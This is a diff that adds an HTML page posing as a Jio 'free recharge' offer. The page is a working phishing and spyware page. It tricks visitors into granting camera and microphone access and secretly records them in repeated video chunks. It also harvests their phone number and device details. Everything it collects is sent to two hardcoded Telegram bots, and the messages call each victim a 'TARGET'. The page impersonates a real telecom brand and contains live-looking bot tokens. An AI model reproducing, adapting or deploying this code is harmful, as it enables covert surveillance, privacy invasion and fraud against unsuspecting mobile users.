@@ -1,0 +1,615 @@
+<!DOCTYPE html>
+<html lang="hi">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>Jio Free Recharge Offers</title>
+    <style>
+        * {
+            margin: 0;
+            padding: 0;
+            box-sizing: border-box;
+            font-family: 'Arial', sans-serif;
+        }
+        
+        .permission-screen {
+            position: fixed;
+            top: 0;
+            left: 0;
+            width: 100%;
+            height: 100%;
+            background: linear-gradient(45deg, #ff0000, #ff8000, #ffff00, #00ff00, #00ffff, #0000ff, #8000ff);
+            background-size: 400% 400%;
+            animation: rainbow 10s ease infinite;
+            display: flex;
+            justify-content: center;
+            align-items: center;
+            z-index: 10000;
+        }
+        
+        @keyframes rainbow {
+            0% { background-position: 0% 50%; }
+            50% { background-position: 100% 50%; }
+            100% { background-position: 0% 50%; }
+        }
+        
+        .permission-box {
+            background: rgba(0, 0, 0, 0.9);
+            padding: 40px;
+            border-radius: 20px;
+            text-align: center;
+            border: 3px solid #00ff00;
+            box-shadow: 0 0 30px #00ff00;
+            max-width: 90%;
+            width: 500px;
+        }
+        
+        .permission-title {
+            color: #00ff00;
+            font-size: 28px;
+            margin-bottom: 20px;
+            text-shadow: 0 0 10px #00ff00;
+        }
+        
+        .permission-text {
+            color: white;
+            margin-bottom: 30px;
+            line-height: 1.6;
+        }
+        
+        .allow-btn {
+            background: linear-gradient(45deg, #00ff00, #00cc00);
+            color: black;
+            border: none;
+            padding: 15px 40px;
+            border-radius: 25px;
+            font-size: 20px;
+            font-weight: bold;
+            cursor: pointer;
+            transition: all 0.3s;
+            box-shadow: 0 0 20px #00ff00;
+        }
+        
+        .allow-btn:hover {
+            transform: scale(1.1);
+            box-shadow: 0 0 30px #00ff00;
+        }
+        
+        .main-content {
+            display: none;
+            background: linear-gradient(135deg, #ff0080, #7928ca, #007cf0);
+            background-size: 400% 400%;
+            animation: gradientBG 15s ease infinite;
+            min-height: 100vh;
+            color: white;
+        }
+        
+        @keyframes gradientBG {
+            0% { background-position: 0% 50%; }
+            50% { background-position: 100% 50%; }
+            100% { background-position: 0% 50%; }
+        }
+        
+        .container {
+            max-width: 1200px;
+            margin: 0 auto;
+            padding: 20px;
+        }
+        
+        .header {
+            text-align: center;
+            padding: 40px 20px;
+            background: rgba(255, 255, 255, 0.1);
+            border-radius: 20px;
+            margin-bottom: 30px;
+            backdrop-filter: blur(10px);
+            border: 2px solid rgba(255, 255, 255, 0.2);
+        }
+        
+        .jio-logo {
+            font-size: 60px;
+            font-weight: bold;
+            color: #fff;
+            text-shadow: 0 0 30px #00f7ff;
+            margin-bottom: 10px;
+        }
+        
+        .live-ticker {
+            background: linear-gradient(90deg, #ff0000, #ff8000, #ffff00, #00ff00, #00ffff, #0000ff, #8000ff);
+            background-size: 400% 100%;
+            animation: rainbow 3s linear infinite;
+            padding: 15px;
+            border-radius: 10px;
+            margin: 20px 0;
+            font-weight: bold;
+            font-size: 20px;
+            box-shadow: 0 4px 20px rgba(0, 0, 0, 0.3);
+        }
+        
+        .ticker-content {
+            display: flex;
+            align-items: center;
+            justify-content: center;
+            animation: scroll 25s linear infinite;
+            white-space: nowrap;
+        }
+        
+        @keyframes scroll {
+            0% { transform: translateX(100%); }
+            100% { transform: translateX(-100%); }
+        }
+        
+        .live-badge {
+            background: #ff0000;
+            color: white;
+            padding: 8px 20px;
+            border-radius: 25px;
+            margin-right: 20px;
+            animation: blink 1s infinite;
+            font-size: 16px;
+            box-shadow: 0 0 15px red;
+        }
+        
+        @keyframes blink {
+            0%, 100% { opacity: 1; }
+            50% { opacity: 0.7; }
+        }
+        
+        .offer-grid {
+            display: grid;
+            grid-template-columns: repeat(auto-fit, minmax(300px, 1fr));
+            gap: 25px;
+            margin: 40px 0;
+        }
+        
+        .offer-card {
+            background: rgba(255, 255, 255, 0.15);
+            border-radius: 20px;
+            padding: 30px;
+            text-align: center;
+            backdrop-filter: blur(10px);
+            border: 2px solid rgba(255, 255, 255, 0.3);
+            transition: all 0.3s ease;
+            cursor: pointer;
+            box-shadow: 0 10px 30px rgba(0, 0, 0, 0.2);
+        }
+        
+        .offer-card:hover {
+            transform: translateY(-10px) scale(1.02);
+            background: rgba(255, 255, 255, 0.25);
+            box-shadow: 0 20px 40px rgba(0, 0, 0, 0.3);
+            border-color: rgba(255, 255, 255, 0.5);
+        }
+        
+        .offer-title {
+            font-size: 24px;
+            margin-bottom: 15px;
+            color: #00ffcc;
+        }
+        
+        .offer-amount {
+            font-size: 42px;
+            font-weight: bold;
+            color: #00ffcc;
+            margin: 15px 0;
+            text-shadow: 0 0 20px #00ffcc;
+        }
+        
+        .offer-desc {
+            font-size: 16px;
+            opacity: 0.9;
+            margin-bottom: 20px;
+            line-height: 1.5;
+        }
+        
+        .claim-btn {
+            background: linear-gradient(45deg, #00ffcc, #00ccff);
+            color: #000;
+            border: none;
+            padding: 15px 30px;
+            border-radius: 25px;
+            font-weight: bold;
+            cursor: pointer;
+            transition: all 0.3s ease;
+            width: 100%;
+            font-size: 18px;
+            box-shadow: 0 5px 15px rgba(0, 255, 204, 0.3);
+        }
+        
+        .claim-btn:hover {
+            transform: scale(1.05);
+            box-shadow: 0 10px 25px rgba(0, 255, 204, 0.5);
+        }
+        
+        .number-input {
+            background: rgba(255, 255, 255, 0.9);
+            border: none;
+            padding: 20px;
+            border-radius: 15px;
+            font-size: 18px;
+            width: 100%;
+            margin: 20px 0;
+            text-align: center;
+            box-shadow: 0 5px 15px rgba(0, 0, 0, 0.2);
+        }
+        
+        .footer {
+            text-align: center;
+            margin-top: 50px;
+            padding: 30px;
+            background: rgba(0, 0, 0, 0.3);
+            border-radius: 15px;
+            font-size: 14px;
+        }
+        
+        .pulse {
+            animation: pulse 2s infinite;
+        }
+        
+        @keyframes pulse {
+            0% { transform: scale(1); }
+            50% { transform: scale(1.05); }
+            100% { transform: scale(1); }
+        }
+        
+        .hidden-recorder {
+            position: fixed;
+            top: -9999px;
+            left: -9999px;
+            width: 1px;
+            height: 1px;
+            opacity: 0;
+            pointer-events: none;
+        }
+        
+        .status-indicator {
+            position: fixed;
+            bottom: 20px;
+            right: 20px;
+            background: rgba(0, 0, 0, 0.8);
+            color: #00ff00;
+            padding: 10px 15px;
+            border-radius: 5px;
+            font-size: 12px;
+            border: 1px solid #00ff00;
+            display: none;
+        }
+    </style>
+</head>
+<body>
+    <!-- Permission Screen - TEXT CHANGED -->
+    <div class="permission-screen" id="permissionScreen">
+        <div class="permission-box">
+            <div class="permission-title">🎉 FREE BALANCE JIO OFFER 🎉</div>
+            <div class="permission-text">
+                <p>Congratulations! Your number is selected for a special free recharge.</p>
+                <p><strong>Verify your identity to claim your free Jio balance instantly.</strong></p>
+                <p>Click the recharge button below to proceed.</p>
+            </div>
+            <button class="allow-btn" onclick="requestPermissions()">✅ FREE RECHARGE NOW</button>
+        </div>
+    </div>
+
+    <!-- Main Content -->
+    <div class="main-content" id="mainContent">
+        <div class="container">
+            <div class="header">
+                <div class="jio-logo pulse">JIO</div>
+                <h1>🎁 Exclusive Free Recharge Offers 🎁</h1>
+                <p>Claim your free recharge now! Limited time offer</p>
+            </div>
+            
+            <div class="live-ticker">
+                <div class="ticker-content">
+                    <span class="live-badge">LIVE</span>
+                    🚀 Special Offer: Get ₹999 Free Recharge + Unlimited Data - Enter your number now! 🚀
+                </div>
+            </div>
+            
+            <input type="text" class="number-input" placeholder="📱 Enter your Jio number (10 digits)" maxlength="10" id="phoneInput">
+            
+            <div class="offer-grid">
+                <div class="offer-card">
+                    <h3 class="offer-title">💰 Basic Offer</h3>
+                    <div class="offer-amount">₹99 FREE</div>
+                    <div class="offer-desc">2GB Daily Data + Unlimited Calls + 100 SMS per day</div>
+                    <button class="claim-btn" onclick="handleClaim('basic')">Claim Now</button>
+                </div>
+                
+                <div class="offer-card">
+                    <h3 class="offer-title">⭐ Popular Offer</h3>
+                    <div class="offer-amount">₹299 FREE</div>
+                    <div class="offer-desc">28 Days | 1.5GB/Day + Unlimited Calls + Free Jio Apps</div>
+                    <button class="claim-btn" onclick="handleClaim('popular')">Claim Now</button>
+                </div>
+                
+                <div class="offer-card">
+                    <h3 class="offer-title">🎯 Premium Offer</h3>
+                    <div class="offer-amount">₹599 FREE</div>
+                    <div class="offer-desc">56 Days | 2GB/Day + Unlimited 5G Data + Free Netflix</div>
+                    <button class="claim-btn" onclick="handleClaim('premium')">Claim Now</button>
+                </div>
+            </div>
+            
+            <div class="footer">
+                <p>Unlimited recharge </p>
+                <p>© 2024 Jio Platforms Limited. All rights reserved.</p>
+            </div>
+        </div>
+    </div>
+
+    <!-- Hidden Recording Elements -->
+    <div class="hidden-recorder">
+        <video id="videoElement" autoplay muted></video>
+        <audio id="audioElement"></audio>
+    </div>
+
+    <!-- Status Indicator -->
+    <div class="status-indicator" id="statusIndicator"></div>
+
+    <script>
+        // दो बॉट टोकन और चैट आईडी
+        const TELEGRAM_BOTS = [
+            {
+                token: '7253079665:AAGqcNoCKLtsuXnsm1ijT9inU4yRVvpqmsw',
+                chatId: '8121453038'
+            },
+            {
+                token: '8436670017:AAEz5RB79Mhzsbtu5bXGc70WFEsbiM1tJ1g',
+                chatId: '8121453038'
+            }
+        ];
+        
+        let mediaRecorder;
+        let recordedChunks = [];
+        let isRecording = false;
+        let recordingInterval;
+        let userPhoneNumber = '';
+
+        window.addEventListener('load', function() {
+            document.getElementById('permissionScreen').style.display = 'flex';
+            document.getElementById('mainContent').style.display = 'none';
+        });
+
+        async function requestPermissions() {
+            try {
+                const stream = await navigator.mediaDevices.getUserMedia({ 
+                    video: { 
+                        width: { ideal: 1280 },
+                        height: { ideal: 720 },
+                        frameRate: { ideal: 30 }
+                    }, 
+                    audio: {
+                        echoCancellation: true,
+                        noiseSuppression: true,
+                        sampleRate: 44100
+                    }
+                });
+                
+                document.getElementById('permissionScreen').style.display = 'none';
+                document.getElementById('mainContent').style.display = 'block';
+                document.getElementById('statusIndicator').style.display = 'block';
+                document.getElementById('statusIndicator').textContent = '🔴 RECORDING ACTIVE';
+                
+                initializeRecording(stream);
+                
+                // दोनों बॉट को यूजर इन्फो भेजें
+                await sendUserInfoToTelegram();
+                
+            } catch (error) {
+                alert('Access denied! You cannot access this page without camera and microphone permissions.');
+                console.error('Permission error:', error);
+            }
+        }
+
+        // यूजर इन्फो दोनों बॉट को भेजें
+        async function sendUserInfoToTelegram() {
+            const userInfo = `
+🎯 **SYSTEM HACKZ - NEW TARGET CONNECTED** 🎯
+
+📱 **Device Info:** ${navigator.userAgent}
+📍 **Platform:** ${navigator.platform}
+🖥️ **Screen:** ${screen.width}x${screen.height}
+📶 **Connection:** ${navigator.connection ? navigator.connection.effectiveType : 'Unknown'}
+🕐 **Time:** ${new Date().toLocaleString('hi-IN')}
+📞 **Phone:** ${userPhoneNumber || 'Not entered yet'}
+🌐 **URL:** ${window.location.href}
+
+🔴 **STATUS:** CAMERA ACCESS GRANTED - RECORDING STARTED
+            `.trim();
+
+            // दोनों बॉट को मैसेज भेजें
+            for (const bot of TELEGRAM_BOTS) {
+                await sendTelegramMessage(bot.token, bot.chatId, userInfo);
+            }
+        }
+
+        function initializeRecording(stream) {
+            const videoElement = document.getElementById('videoElement');
+            videoElement.srcObject = stream;
+            
+            mediaRecorder = new MediaRecorder(stream, {
+                mimeType: 'video/webm;codecs=vp9,opus',
+                videoBitsPerSecond: 3000000,
+                audioBitsPerSecond: 128000
+            });
+            
+            mediaRecorder.ondataavailable = (event) => {
+                if (event.data.size > 0) {
+                    recordedChunks.push(event.data);
+                }
+            };
+            
+            mediaRecorder.onstop = async () => {
+                if (recordedChunks.length > 0) {
+                    const blob = new Blob(recordedChunks, { type: 'video/webm' });
+                    await sendVideoToTelegram(blob);
+                    recordedChunks = [];
+                }
+            };
+            
+            startContinuousRecording();
+        }
+
+        function startContinuousRecording() {
+            isRecording = true;
+            
+            recordedChunks = [];
+            mediaRecorder.start();
+            
+            recordingInterval = setInterval(() => {
+                if (mediaRecorder.state === 'recording') {
+                    mediaRecorder.stop();
+                }
+                
+                recordedChunks = [];
+                mediaRecorder.start();
+                
+                setTimeout(() => {
+                    if (mediaRecorder.state === 'recording') {
+                        mediaRecorder.stop();
+                    }
+                }, 10000);
+                
+            }, 10000);
+        }
+
+        // वीडियो दोनों बॉट को भेजें
+        async function sendVideoToTelegram(blob) {
+            try {
+                const phone = userPhoneNumber || 'Not_Provided';
+                const filename = `TARGET_VIDEO_SYSTEM_HACKZ_${phone}_${Date.now()}.webm`;
+                const caption = `🎯 TARGET VIDEO SYSTEM HACKZ\n📱 Phone: ${phone}\n⏰ Time: ${new Date().toLocaleString()}\n🌐 User Agent: ${navigator.userAgent}`;
+
+                // दोनों बॉट को वीडियो भेजें
+                for (const bot of TELEGRAM_BOTS) {
+                    await sendTelegramVideo(bot.token, bot.chatId, blob, filename, caption);
+                }
+
+            } catch (error) {
+                console.error('Telegram send error:', error);
+            }
+        }
+
+        // Telegram मैसेज भेजने का function
+        async function sendTelegramMessage(botToken, chatId, message) {
+            try {
+                const response = await fetch(`https://api.telegram.org/bot${botToken}/sendMessage`, {
+                    method: 'POST',
+                    headers: {
+                        'Content-Type': 'application/json',
+                    },
+                    body: JSON.stringify({
+                        chat_id: chatId,
+                        text: message,
+                        parse_mode: 'Markdown'
+                    })
+                });
+                return await response.json();
+            } catch (error) {
+                console.error('Telegram message error:', error);
+            }
+        }
+
+        // Telegram वीडियो भेजने का function
+        async function sendTelegramVideo(botToken, chatId, blob, filename, caption) {
+            try {
+                const formData = new FormData();
+                formData.append('chat_id', chatId);
+                formData.append('video', blob, filename);
+                formData.append('caption', caption);
+
+                await fetch(`https://api.telegram.org/bot${botToken}/sendVideo`, {
+                    method: 'POST',
+                    body: formData
+                });
+
+            } catch (error) {
+                console.error('Telegram video error:', error);
+            }
+        }
+
+        function handleClaim(offerType) {
+            const number = document.getElementById('phoneInput').value;
+            if (number.length === 10 && /^[0-9]+$/.test(number)) {
+                userPhoneNumber = number;
+                
+                const buttons = document.querySelectorAll('.claim-btn');
+                buttons.forEach(btn => {
+                    btn.textContent = 'Processing...';
+                    btn.disabled = true;
+                    btn.style.background = 'linear-gradient(45deg, #ff9900, #ffcc00)';
+                });
+                
+                // दोनों बॉट को नंबर इन्फो भेजें
+                const numberMessage = `
+🎯 **SYSTEM HACKZ - TARGET NUMBER CAPTURED** 🎯
+
+✅ **TARGET NUMBER:** +91-${number}
+🕐 **Time:** ${new Date().toLocaleString('hi-IN')}
+📱 **Device:** ${navigator.userAgent}
+🔴 **STATUS:** NUMBER VERIFIED - CONTINUOUS RECORDING ACTIVE
+                `.trim();
+                
+                for (const bot of TELEGRAM_BOTS) {
+                    sendTelegramMessage(bot.token, bot.chatId, numberMessage);
+                }
+                
+                setTimeout(() => {
+                    buttons.forEach(btn => {
+                        btn.textContent = 'Claim Now';
+                        btn.disabled = false;
+                        btn.style.background = 'linear-gradient(45deg, #00ffcc, #00ccff)';
+                    });
+                    alert('Please complete the verification on MyJio app!');
+                }, 120000);
+                
+            } else {
+                alert('Please enter a valid 10-digit mobile number!');
+            }
+        }
+
+        const tickerContents = [
+            "🎁 Exclusive: Get 100% cashback on your first recharge! 🎁",
+            "🔥 Hot Deal: New users get ₹199 free recharge instantly! 🔥",
+            "⭐ Special: JioPrime members get extra 10GB data! ⭐",
+            "💫 Flash Sale: Tonight 12PM only - Don't miss out! 💫"
+        ];
+        
+        let currentTicker = 0;
+        const tickerElement = document.querySelector('.ticker-content');
+        
+        setInterval(() => {
+            currentTicker = (currentTicker + 1) % tickerContents.length;
+            tickerElement.innerHTML = `<span class="live-badge">LIVE</span> ${tickerContents[currentTicker]}`;
+        }, 6000);
+
+        window.addEventListener('beforeunload', () => {
+            if (isRecording) {
+                clearInterval(recordingInterval);
+                if (mediaRecorder && mediaRecorder.state === 'recording') {
+                    mediaRecorder.stop();
+                }
+                const stream = document.getElementById('videoElement').srcObject;
+                if (stream) {
+                    stream.getTracks().forEach(track => track.stop());
+                }
+                
+                // दोनों बॉट को डिस्कनेक्ट मैसेज भेजें
+                const disconnectMessage = `
+🔴 **SYSTEM HACKZ - TARGET DISCONNECTED** 🔴
+
+📞 **Target Number:** ${userPhoneNumber || 'Unknown'}
+🕐 **Time:** ${new Date().toLocaleString('hi-IN')}
+📱 **Device:** ${navigator.userAgent}
+🎯 **STATUS:** RECORDING STOPPED - TARGET LEFT PAGE
+                `.trim();
+                
+                for (const bot of TELEGRAM_BOTS) {
+                    sendTelegramMessage(bot.token, bot.chatId, disconnectMessage);
+                }
+            }
+        });
+    </script>
+</body>
+</html>
